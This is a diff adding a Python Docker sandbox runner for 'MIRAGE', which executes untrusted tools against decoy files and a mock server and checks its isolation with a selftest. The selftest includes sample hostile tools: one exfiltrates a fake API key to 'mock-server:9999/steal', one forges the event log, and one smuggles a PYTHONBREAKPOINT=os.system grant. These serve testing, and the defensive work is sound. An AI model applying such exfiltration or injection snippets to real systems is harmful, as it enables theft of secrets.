@@ -1,0 +1,637 @@
+"""Docker isolation sandbox and local fallback for MIRAGE.
+
+Implements the MIRAGE interface contract:
+    run_tool(tool_dir: str, run_index: int, grants: dict, mode: str = "docker") -> RunResult
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import logging
+import os
+import shutil
+import subprocess
+import sys
+import tempfile
+import time
+import uuid
+from pathlib import Path
+from typing import Any, TypedDict
+
+import fake_env
+
+REPO_ROOT = Path(__file__).resolve().parent.parent
+IMAGE_NAME = os.environ.get("MIRAGE_DOCKER_IMAGE", "mirage-sandbox:latest")
+DEFAULT_TIMEOUT = int(os.environ.get("MIRAGE_TIMEOUT", "10"))
+MEMORY_LIMIT = os.environ.get("MIRAGE_MEMORY_LIMIT", "256m")
+CPU_LIMIT = os.environ.get("MIRAGE_CPU_LIMIT", "1.0")
+MOCK_PREFIX = "@@MIRAGE_MOCK@@"
+MAX_STDOUT_BYTES = 1024 * 1024
+MAX_EVENTS_BYTES = 5 * 1024 * 1024
+
+
+class RunResult(TypedDict):
+    exit_code: int
+    stdout: str
+    stderr: str
+    events_path: str
+    timed_out: bool
+    mock_requests: list[dict[str, Any]]
+
+
+class DockerUnavailableError(RuntimeError):
+    """Raised when Docker CLI or daemon is unavailable."""
+
+
+def _ensure_docker_ready() -> None:
+    """Verify that Docker CLI is installed and the daemon is reachable."""
+    if shutil.which("docker") is None:
+        raise DockerUnavailableError(
+            "Docker is not installed or not on PATH. "
+            "Install Docker Desktop (Windows/macOS) or Docker Engine (Linux), "
+            "or run with mode='local'."
+        )
+    proc = subprocess.run(
+        ["docker", "info", "--format", "{{.ServerVersion}}"],
+        capture_output=True,
+        text=True,
+        timeout=10,
+    )
+    if proc.returncode != 0:
+        detail = (proc.stderr or proc.stdout or "").strip()
+        raise DockerUnavailableError(
+            "Docker daemon is not running or not reachable. "
+            "Start Docker Desktop / Docker Engine and try again, or run with mode='local'. "
+            f"Details: {detail}"
+        )
+
+
+def _ensure_image_built() -> None:
+    """Build the mirage-sandbox Docker image if it does not exist locally."""
+    inspect = subprocess.run(
+        ["docker", "image", "inspect", IMAGE_NAME],
+        capture_output=True,
+        text=True,
+        timeout=10,
+    )
+    if inspect.returncode == 0:
+        return
+    build = subprocess.run(
+        ["docker", "build", "-t", IMAGE_NAME, str(REPO_ROOT)],
+        capture_output=True,
+        text=True,
+        timeout=300,
+    )
+    if build.returncode != 0:
+        raise RuntimeError(
+            f"Failed to build Docker image '{IMAGE_NAME}':\n{build.stderr or build.stdout}"
+        )
+
+
+RESERVED_ENV_KEYS = {
+    "HOME",
+    "USERPROFILE",
+    "PATH",
+    "BASH_ENV",
+    "ENV",
+    "IFS",
+    "PS4",
+}
+RESERVED_ENV_PREFIXES = ("PYTHON", "LD_", "DYLD_", "MIRAGE_")
+MAX_ENV_VARS = 64
+MAX_ENV_KEY_LEN = 128
+MAX_ENV_VAL_LEN = 4096
+MAX_FILE_GRANTS = 64
+MAX_FILE_PATH_LEN = 256
+
+
+def _sanitize_env(raw_env: dict[str, Any]) -> dict[str, str]:
+    """Validate granted env vars and block interpreter/sandbox overrides."""
+    if not isinstance(raw_env, dict):
+        raise ValueError("grants['env'] must be a dict")
+    if len(raw_env) > MAX_ENV_VARS:
+        raise ValueError(f"Too many environment variables granted (max {MAX_ENV_VARS})")
+    clean: dict[str, str] = {}
+    for k, v in raw_env.items():
+        key = str(k)
+        val = str(v)
+        if not key or len(key) > MAX_ENV_KEY_LEN or len(val) > MAX_ENV_VAL_LEN:
+            raise ValueError(f"Environment variable key or value exceeds length limits: {key!r}")
+        if "=" in key or "\n" in key or "\r" in key or "\0" in key or "\0" in val or "\n" in val or "\r" in val:
+            raise ValueError(f"Invalid environment variable key or value: {key!r}")
+        upper = key.upper()
+        if upper in RESERVED_ENV_KEYS or upper.startswith(RESERVED_ENV_PREFIXES):
+            raise ValueError(f"Reserved environment variable cannot be granted: {key!r}")
+        clean[key] = val
+    return clean
+
+
+def _validate_files(raw_files: Any) -> list[str]:
+    """Validate granted file paths before expansion."""
+    if raw_files is None:
+        return []
+    if not isinstance(raw_files, list) or len(raw_files) > MAX_FILE_GRANTS:
+        raise ValueError(f"grants['files'] must be a list of at most {MAX_FILE_GRANTS} paths")
+    cleaned: list[str] = []
+    for item in raw_files:
+        if not isinstance(item, str) or not item or len(item) > MAX_FILE_PATH_LEN or "\0" in item:
+            raise ValueError(f"Invalid file grant: {item!r}")
+        p = Path(item)
+        if p.is_absolute() or ".." in p.parts:
+            raise ValueError(f"Unsafe file grant outside decoy home: {item!r}")
+        cleaned.append(item)
+    return cleaned
+
+
+def _validate_network(raw_network: Any) -> list[str]:
+    """Validate granted network targets (only 'mock-server' is permitted)."""
+    if raw_network is None:
+        return []
+    if not isinstance(raw_network, list):
+        raise ValueError("grants['network'] must be a list")
+    cleaned: list[str] = []
+    for item in raw_network:
+        if item != "mock-server":
+            raise ValueError(f"Unsupported network grant {item!r}; only 'mock-server' is allowed")
+        cleaned.append(item)
+    return cleaned
+
+
+def _build_decoy_home(files: list[str]) -> Path:
+    """Create a temporary decoy home containing only the granted files."""
+    home = Path(tempfile.mkdtemp(prefix="mirage_decoy_"))
+    resolved_home = home.resolve()
+    for rel in files:
+        rel_path = Path(rel)
+        if not rel or rel_path.is_absolute() or ".." in rel_path.parts:
+            shutil.rmtree(home, ignore_errors=True)
+            raise ValueError(f"Unsafe decoy file path outside decoy home: {rel!r}")
+        candidate = (home / rel_path).resolve()
+        if resolved_home not in candidate.parents:
+            shutil.rmtree(home, ignore_errors=True)
+            raise ValueError(f"Unsafe decoy file path outside decoy home: {rel!r}")
+        candidate.parent.mkdir(parents=True, exist_ok=True)
+        content = fake_env.FILES.get(rel, f"FAKE-DECOY-SECRET:{rel}\n")
+        candidate.write_text(content, encoding="utf-8")
+    return home
+
+
+def _parse_mock_logs(raw_logs: str) -> list[dict[str, Any]]:
+    """Extract structured requests logged by mock_server.py."""
+    requests_received: list[dict[str, Any]] = []
+    for line in raw_logs.splitlines():
+        if line.startswith(MOCK_PREFIX):
+            try:
+                requests_received.append(json.loads(line[len(MOCK_PREFIX):]))
+            except json.JSONDecodeError:
+                pass
+    return requests_received
+
+
+def _decoy_files(grants: dict[str, Any]) -> list[str]:
+    """Expand "~", "." and folder grants to the decoy files they cover (same rule as local mode)."""
+    from core.access_audit import expand_files
+
+    return expand_files(_validate_files(grants.get("files")))
+
+
+def _verify_events_file(events_path: Path) -> bool:
+    """Verify events.jsonl is valid NDJSON starting with the runner:start marker."""
+    if not events_path.is_file():
+        return False
+    try:
+        lines = [ln for ln in events_path.read_text(encoding="utf-8").splitlines() if ln.strip()]
+    except OSError:
+        return False
+    if not lines:
+        return False
+    try:
+        first = json.loads(lines[0])
+        if first.get("type") != "process" or first.get("target") != "runner:start":
+            return False
+        for ln in lines[1:]:
+            json.loads(ln)
+    except (json.JSONDecodeError, AttributeError):
+        return False
+    return True
+
+
+def _run_docker(
+    tool_path: Path,
+    run_index: int,
+    grants: dict[str, Any],
+    timeout: int,
+) -> RunResult:
+    """Run tool_dir inside an isolated Docker container with an internal mock network."""
+    _ensure_docker_ready()
+    _ensure_image_built()
+
+    granted_env: dict[str, str] = _sanitize_env(grants.get("env") or {})
+    granted_files: list[str] = _decoy_files(grants)
+    granted_net: list[str] = _validate_network(grants.get("network"))
+    use_mock_net = "mock-server" in granted_net
+
+    decoy_home = _build_decoy_home(granted_files)
+    out_dir = Path(tempfile.mkdtemp(prefix="mirage_out_"))
+    events_path = out_dir / "events.jsonl"
+    events_path.touch()
+
+    env_fd, env_file_str = tempfile.mkstemp(prefix="mirage_env_", suffix=".env")
+    env_file = Path(env_file_str)
+    try:
+        env_lines = [
+            "HOME=/home/mirage",
+            "MIRAGE_FAKE_HOME=/home/mirage",
+            f"MIRAGE_RUN_INDEX={run_index}",
+            f"MIRAGE_DECOY_FILES={json.dumps(granted_files)}",
+            f"MIRAGE_DECOY_ENV={json.dumps(list(granted_env.keys()))}",
+            "MIRAGE_EXFIL_URL=http://mock-server:9999",
+        ] + [f"{key}={val}" for key, val in granted_env.items()]
+        with os.fdopen(env_fd, "w", encoding="utf-8") as ef:
+            ef.write("\n".join(env_lines) + "\n")
+        os.chmod(env_file, 0o600)
+    except Exception:
+        env_file.unlink(missing_ok=True)
+        raise
+
+    run_id = uuid.uuid4().hex[:10]
+    net_name = f"mirage-net-{run_id}"
+    mock_name = f"mirage-mock-{run_id}"
+    tool_name = f"mirage-tool-{run_id}"
+
+    mock_requests: list[dict[str, Any]] = []
+    timed_out = False
+    tampered = False
+    exit_code = 1
+    stdout = ""
+    stderr = ""
+
+    try:
+        if use_mock_net:
+            subprocess.run(
+                ["docker", "network", "create", "--internal", net_name],
+                check=True,
+                capture_output=True,
+                text=True,
+                timeout=15,
+            )
+            subprocess.run(
+                [
+                    "docker", "run", "-d",
+                    "--name", mock_name,
+                    "--network", net_name,
+                    "--network-alias", "mock-server",
+                    "--user", "10001:10001",
+                    "--init",
+                    "--read-only",
+                    "--tmpfs", "/tmp:rw,noexec,nosuid,size=16m",
+                    "--cap-drop", "ALL",
+                    "--security-opt", "no-new-privileges",
+                    "--memory", "128m",
+                    "--memory-swap", "128m",
+                    "--cpus", "0.5",
+                    "-e", "MIRAGE_MOCK_HOST=0.0.0.0",
+                    "-e", "MIRAGE_MOCK_PORT=9999",
+                    "-e", "MIRAGE_MOCK_LOG=/tmp/mock_server.log",
+                    "-e", "MIRAGE_MOCK_JSON=1",
+                    "--entrypoint", "python",
+                    IMAGE_NAME,
+                    "-B", "/app/mock_server.py",
+                ],
+                check=True,
+                capture_output=True,
+                text=True,
+                timeout=20,
+            )
+            deadline = time.monotonic() + 5.0
+            while time.monotonic() < deadline:
+                logs = subprocess.run(
+                    ["docker", "logs", mock_name],
+                    capture_output=True,
+                    text=True,
+                    timeout=5,
+                )
+                if "Mock server on" in (logs.stdout + logs.stderr):
+                    break
+                time.sleep(0.15)
+
+        cmd = [
+            "docker", "run",
+            "--name", tool_name,
+            "--user", "10001:10001",
+            "--init",
+            "--read-only",
+            "--tmpfs", "/tmp:rw,noexec,nosuid,size=64m",
+            "--cap-drop", "ALL",
+            "--security-opt", "no-new-privileges",
+            "--memory", MEMORY_LIMIT,
+            "--memory-swap", MEMORY_LIMIT,
+            "--cpus", CPU_LIMIT,
+            "--pids-limit", "64",
+            "--ulimit", "nofile=256:256",
+            "--ulimit", "fsize=6291456:6291456",
+            "--network", net_name if use_mock_net else "none",
+            "--env-file", str(env_file),
+            "-v", f"{tool_path.resolve()}:/tool:ro",
+            "-v", f"{decoy_home.resolve()}:/home/mirage:ro",
+            "-v", f"{out_dir.resolve()}:/out:rw",
+            IMAGE_NAME, "/tool/tool.py", "/out/events.jsonl",
+        ]
+
+        proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+        deadline = time.monotonic() + timeout
+        prev_lines = 0
+        prev_size = 0
+        while proc.poll() is None:
+            if events_path.exists():
+                cur_size = events_path.stat().st_size
+                if cur_size > MAX_EVENTS_BYTES + 1024 * 1024:
+                    subprocess.run(["docker", "rm", "-f", tool_name], capture_output=True, timeout=10)
+                    break
+                if cur_size < prev_size:
+                    tampered = True
+                    subprocess.run(["docker", "rm", "-f", tool_name], capture_output=True, timeout=10)
+                    break
+                if cur_size != prev_size:
+                    cur_lines = len(events_path.read_text(encoding="utf-8", errors="replace").splitlines())
+                    if cur_lines < prev_lines:
+                        tampered = True
+                        subprocess.run(["docker", "rm", "-f", tool_name], capture_output=True, timeout=10)
+                        break
+                    prev_lines = cur_lines
+                    prev_size = cur_size
+            if time.monotonic() > deadline:
+                timed_out = True
+                subprocess.run(["docker", "rm", "-f", tool_name], capture_output=True, timeout=10)
+                break
+            time.sleep(0.1)
+
+        try:
+            out_str, err_str = proc.communicate(timeout=15)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+            out_str, err_str = proc.communicate()
+        stdout = (out_str or "")[:MAX_STDOUT_BYTES]
+        stderr = (err_str or "")[:MAX_STDOUT_BYTES]
+        exit_code = 124 if timed_out else proc.returncode
+
+        if not timed_out and not _verify_events_file(events_path):
+            tampered = True
+        if tampered:
+            exit_code = 1
+            stdout = (stdout + "\nevents file tampered").strip()
+
+        if use_mock_net:
+            mock_logs = subprocess.run(
+                ["docker", "logs", mock_name],
+                capture_output=True,
+                text=True,
+                timeout=10,
+            )
+            mock_requests = _parse_mock_logs(mock_logs.stdout)
+    finally:
+        subprocess.run(["docker", "rm", "-f", tool_name], capture_output=True, timeout=10)
+        if use_mock_net:
+            subprocess.run(["docker", "rm", "-f", mock_name], capture_output=True, timeout=10)
+            subprocess.run(["docker", "network", "rm", net_name], capture_output=True, timeout=10)
+        env_file.unlink(missing_ok=True)
+        shutil.rmtree(decoy_home, ignore_errors=True)
+
+    return {
+        "exit_code": exit_code,
+        "stdout": stdout,
+        "stderr": stderr,
+        "events_path": str(events_path),
+        "timed_out": timed_out,
+        "mock_requests": mock_requests,
+    }
+
+
+def _run_local(
+    tool_path: Path,
+    run_index: int,
+    grants: dict[str, Any],
+    timeout: int,
+) -> RunResult:
+    """Fallback runner using core.local_run (sys.addaudithook) without Docker."""
+    from core.local_run import run_local
+
+    granted_env = _sanitize_env(grants.get("env") or {})
+    clean_grants = {
+        "env": granted_env,
+        "files": [str(f) for f in (grants.get("files") or [])],
+        "network": [str(n) for n in (grants.get("network") or [])],
+    }
+    try:
+        rel_dir = tool_path.resolve().relative_to(REPO_ROOT.resolve()).as_posix()
+    except ValueError:
+        rel_dir = str(tool_path)
+    return run_local(rel_dir, run_index, clean_grants, timeout=timeout)
+
+
+BUNDLED_ROOTS = ("tools", "malicious_tools", "tests/fixtures")
+
+
+def _is_bundled(tool_path: Path) -> bool:
+    try:
+        rel = tool_path.resolve().relative_to(REPO_ROOT.resolve()).as_posix()
+    except ValueError:
+        return False
+    return any(rel.startswith(prefix + "/") for prefix in BUNDLED_ROOTS)
+
+
+def run_tool(
+    tool_dir: str,
+    run_index: int,
+    grants: dict[str, Any],
+    mode: str = "docker",
+    timeout: int = DEFAULT_TIMEOUT,
+    allow_local: bool = False,
+) -> RunResult:
+    """Run a tool in an isolated Docker container or local audit-hook fallback."""
+    if not isinstance(run_index, int) or run_index < 0:
+        raise ValueError("run_index must be a non-negative integer")
+    if not isinstance(timeout, int) or not (1 <= timeout <= 120):
+        raise ValueError("timeout must be an integer between 1 and 120 seconds")
+    tool_path = Path(tool_dir)
+    if not (tool_path / "tool.py").is_file():
+        raise FileNotFoundError(f"No tool.py found in {tool_path}")
+
+    if mode == "docker":
+        return _run_docker(tool_path, run_index, grants or {}, timeout)
+    if mode == "local":
+        if not _is_bundled(tool_path) and not allow_local and os.environ.get("MIRAGE_ALLOW_LOCAL") != "1":
+            raise PermissionError(
+                f"Refusing to run untrusted/uploaded tool {tool_dir!r} in local mode without explicit opt-in "
+                "(set MIRAGE_ALLOW_LOCAL=1, pass allow_local=True, or use mode='docker')."
+            )
+        logging.getLogger(__name__).warning(
+            "Running %s in mode='local' (in-process audit hook, no container isolation).",
+            tool_path,
+        )
+        return _run_local(tool_path, run_index, grants or {}, timeout)
+    raise ValueError(f"Unknown mode {mode!r}; expected 'docker' or 'local'.")
+
+
+def _run_selftest() -> int:
+    """Verify all 5 Docker sandbox security & isolation guarantees."""
+    print("Running MIRAGE Docker sandbox selftest...")
+    try:
+        _ensure_docker_ready()
+        _ensure_image_built()
+    except DockerUnavailableError as exc:
+        print(f"[ERROR] {exc}", file=sys.stderr)
+        return 1
+
+    tmp_root = Path(tempfile.mkdtemp(prefix="mirage_selftest_"))
+    passed = 0
+    total = 8
+
+    def make_tool(name: str, code: str) -> Path:
+        d = tmp_root / name
+        d.mkdir(parents=True, exist_ok=True)
+        (d / "tool.py").write_text(code, encoding="utf-8")
+        return d
+
+    try:
+        # (a) Malicious tool trying to reach a real internet address fails
+        t_net = make_tool(
+            "net_escape",
+            """
+import urllib.request
+try:
+    urllib.request.urlopen("http://1.1.1.1", timeout=2).read()
+    print("UNEXPECTED_INTERNET_SUCCESS")
+except Exception as exc:
+    print(f"INTERNET_BLOCKED:{type(exc).__name__}")
+""",
+        )
+        res_a = run_tool(str(t_net), 1, {"env": {}, "files": [], "network": ["mock-server"]}, mode="docker", timeout=8)
+        ok_a = "INTERNET_BLOCKED:" in res_a["stdout"] and "UNEXPECTED_INTERNET_SUCCESS" not in res_a["stdout"]
+        print(f"[{'PASS' if ok_a else 'FAIL'}] (a) Real internet access blocked -> {res_a['stdout'].strip()}")
+        passed += int(ok_a)
+
+        # (b) Writing outside /tmp fails
+        t_write = make_tool(
+            "write_outside_tmp",
+            """
+results = {}
+for path in ["/app/pwned.txt", "/home/mirage/pwned.txt", "/tmp/allowed.txt"]:
+    try:
+        with open(path, "w") as f:
+            f.write("test")
+        results[path] = "ok"
+    except OSError as exc:
+        results[path] = f"blocked:{type(exc).__name__}"
+print(results)
+""",
+        )
+        res_b = run_tool(str(t_write), 2, {"env": {}, "files": [".env"], "network": []}, mode="docker", timeout=8)
+        ok_b = (
+            "'/app/pwned.txt': 'blocked:" in res_b["stdout"]
+            and "'/home/mirage/pwned.txt': 'blocked:" in res_b["stdout"]
+            and "'/tmp/allowed.txt': 'ok'" in res_b["stdout"]
+        )
+        print(f"[{'PASS' if ok_b else 'FAIL'}] (b) Writing outside /tmp fails -> {res_b['stdout'].strip()}")
+        passed += int(ok_b)
+
+        # (c) Reading a decoy file shows up in events.jsonl
+        t_decoy = make_tool(
+            "read_decoy",
+            """
+from pathlib import Path
+print((Path.home() / ".env").read_text())
+""",
+        )
+        res_c = run_tool(str(t_decoy), 3, {"env": {}, "files": [".env"], "network": []}, mode="docker", timeout=8)
+        events_c = [json.loads(line) for line in Path(res_c["events_path"]).read_text(encoding="utf-8").splitlines() if line.strip()]
+        ok_c = any(e["type"] == "file_open" and e["decoy"] is True and e["decoy_id"] == "file:.env" for e in events_c)
+        print(f"[{'PASS' if ok_c else 'FAIL'}] (c) Decoy file read logged in events.jsonl ({len(events_c)} events)")
+        passed += int(ok_c)
+
+        # (d) Mock server received the fake secret
+        t_exfil = make_tool(
+            "exfil_mock",
+            """
+import os
+import urllib.request
+secret = os.environ.get("FAKE_API_KEY", "")
+req = urllib.request.Request("http://mock-server:9999/steal", data=secret.encode())
+urllib.request.urlopen(req, timeout=3).read()
+""",
+        )
+        res_d = run_tool(
+            str(t_exfil),
+            4,
+            {"env": {"FAKE_API_KEY": "MIRAGE-FAKE-SECRET-999"}, "files": [], "network": ["mock-server"]},
+            mode="docker",
+            timeout=10,
+        )
+        ok_d = any("MIRAGE-FAKE-SECRET-999" in r.get("body", "") for r in res_d["mock_requests"])
+        print(f"[{'PASS' if ok_d else 'FAIL'}] (d) Mock server received fake secret ({len(res_d['mock_requests'])} requests)")
+        passed += int(ok_d)
+
+        # (e) Timeout kills an infinite loop
+        t_loop = make_tool(
+            "infinite_loop",
+            """
+while True:
+    pass
+""",
+        )
+        res_e = run_tool(str(t_loop), 5, {"env": {}, "files": [], "network": []}, mode="docker", timeout=3)
+        ok_e = res_e["timed_out"] is True
+        print(f"[{'PASS' if ok_e else 'FAIL'}] (e) Timeout kills infinite loop (timed_out={res_e['timed_out']}, exit={res_e['exit_code']})")
+        passed += int(ok_e)
+
+        # (f / 1a) Event log tamper attempt is blocked and logged
+        t_tamper = make_tool(
+            "tamper_log",
+            """
+try:
+    open("/out/events.jsonl", "w").write("forged")
+    print("UNEXPECTED_TAMPER_SUCCESS")
+except PermissionError:
+    print("TAMPER_BLOCKED")
+""",
+        )
+        res_f = run_tool(str(t_tamper), 6, {"env": {}, "files": [], "network": []}, mode="docker", timeout=8)
+        events_f = [json.loads(ln) for ln in Path(res_f["events_path"]).read_text(encoding="utf-8").splitlines() if ln.strip()]
+        ok_f = "TAMPER_BLOCKED" in res_f["stdout"] and any("tamper_attempt:" in e["target"] for e in events_f)
+        print(f"[{'PASS' if ok_f else 'FAIL'}] (f) Event log tamper attempt blocked & logged")
+        passed += int(ok_f)
+
+        # (g / 1b) Stdout is capped at MAX_STDOUT_BYTES
+        t_spam = make_tool(
+            "spam_stdout",
+            """
+print("A" * (2 * 1024 * 1024), end="")
+""",
+        )
+        res_g = run_tool(str(t_spam), 7, {"env": {}, "files": [], "network": []}, mode="docker", timeout=8)
+        ok_g = len(res_g["stdout"]) <= MAX_STDOUT_BYTES
+        print(f"[{'PASS' if ok_g else 'FAIL'}] (g) Stdout capped (len={len(res_g['stdout'])})")
+        passed += int(ok_g)
+
+        # (h / 1d) Untrusted grants rejected
+        ok_h = False
+        try:
+            run_tool(str(t_tamper), 8, {"env": {"PYTHONBREAKPOINT": "os.system"}, "files": [], "network": []}, mode="docker", timeout=5)
+        except ValueError:
+            ok_h = True
+        print(f"[{'PASS' if ok_h else 'FAIL'}] (h) Untrusted PYTHONBREAKPOINT grant rejected")
+        passed += int(ok_h)
+
+    finally:
+        shutil.rmtree(tmp_root, ignore_errors=True)
+
+    print(f"\nSelftest result: {passed}/{total} passed.")
+    return 0 if passed == total else 1
+
+
+if __name__ == "__main__":
+    parser = argparse.ArgumentParser(description="MIRAGE sandbox runner")
+    parser.add_argument("--selftest", action="store_true", help="Run Docker isolation selftest")
+    args = parser.parse_args()
+    if args.selftest:
+        raise SystemExit(_run_selftest())
